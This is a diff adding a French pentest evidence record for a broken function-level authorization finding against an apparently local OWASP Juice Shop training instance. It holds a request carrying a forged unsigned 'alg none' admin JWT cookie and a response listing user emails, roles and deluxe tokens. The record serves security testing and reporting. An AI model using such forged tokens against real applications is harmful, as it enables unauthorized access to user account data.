@@ -1,0 +1,36 @@
+=== PREUVE T05 — BFLA liste des utilisateurs ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : A
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A01:2025 / API5:2023 BFLA
+Observation  : un client accède à la liste des comptes : 29 comptes, dont 0 avec hash de mot de passe exposé
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+GET http://127.0.0.1:3000/api/Users/ HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+
+--- RÉPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+ETag: W/"20b5-k/YpLXFmNer+vYd54+lZhbQoAAk"
+Vary: Accept-Encoding
+Content-Encoding: gzip
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+{"status":"success","data":[{"id":1,"username":"","email":"admin@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/defaultAdmin.png","isActive":true,"createdAt":"2026-12-02T18:39:20.733Z","updatedAt":"2026-12-02T18:39:20.733Z","deletedAt":null},{"id":2,"username":"","email":"jim@juice-sh.op","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.733Z","updatedAt":"2026-12-02T18:39:20.733Z","deletedAt":null},{"id":3,"username":"","email":"bender@juice-sh.op","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.733Z","updatedAt":"2026-12-02T18:39:20.733Z","deletedAt":null},{"id":4,"username":"bkimminich","email":"bjoern.kimminich@gmail.com","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/defaultAdmin.png","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":5,"username":"","email":"ciso@juice-sh.op","role":"deluxe","deluxeToken":"d715c2c75d4a42d3825a050e0a0163c1959b51165373f17bd8eed7b1e05bf20d","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":6,"username":"","email":"support@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/defaultAdmin.png","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":7,"username":"","email":"morty@juice-sh.op","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":8,"username":"","email":"mc.safesearch@juice-sh.op","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":9,"username":"","email":"J12934@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/defaultAdmin.png","isActive":true,"createdAt":"2026-12-02T18:39:20.734Z","updatedAt":"2026-12-02T18:39:20.734Z","deletedAt":null},{"id":10,"username":"wurstbrot","email":"wurstbrot@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/defaultAdmin.png","isActive":true,"createdAt":"2026-12-02T18:39:20.735Z","updatedAt":"2026-12-02T18:39:20.735Z","deletedAt":null},{"id":11,"username":"","email":"amy@juice-sh.op","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.735Z","updatedAt":"2026-12-02T18:39:20.735Z","deletedAt":null},{"id":12,"username":"","email":"bjoern@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/12.png","isActive":true,"createdAt":"2026-12-02T18:39:20.735Z","updatedAt":"2026-12-02T18:39:20.735Z","deletedAt":null},{"id":13,"username":"","email":"bjoern@owasp.org","role":"deluxe","deluxeToken":"efe2f1599e2d93440d5243a1ffaf5a413b70cf3ac97156bd6fab9b5ddfcbe0e4","lastLoginIp":"","profileImage":"assets/public/images/uploads/13.jpg","isActive":true,"createdAt":"2026-12-02T18:39:20.735Z","updatedAt":"2026-12-02T18:39:20.735Z","deletedAt":null},{"id":15,"username":"","email":"accountant@juice-sh.op","role":"accounting","deluxeToken":"","lastLoginIp":"123.456.789","profileImage":"assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-12-02T18:39:20.735Z","updatedAt":"2026-12-02T18:39:20.735Z"
+[… corps tronqué : 8373 octets au total]
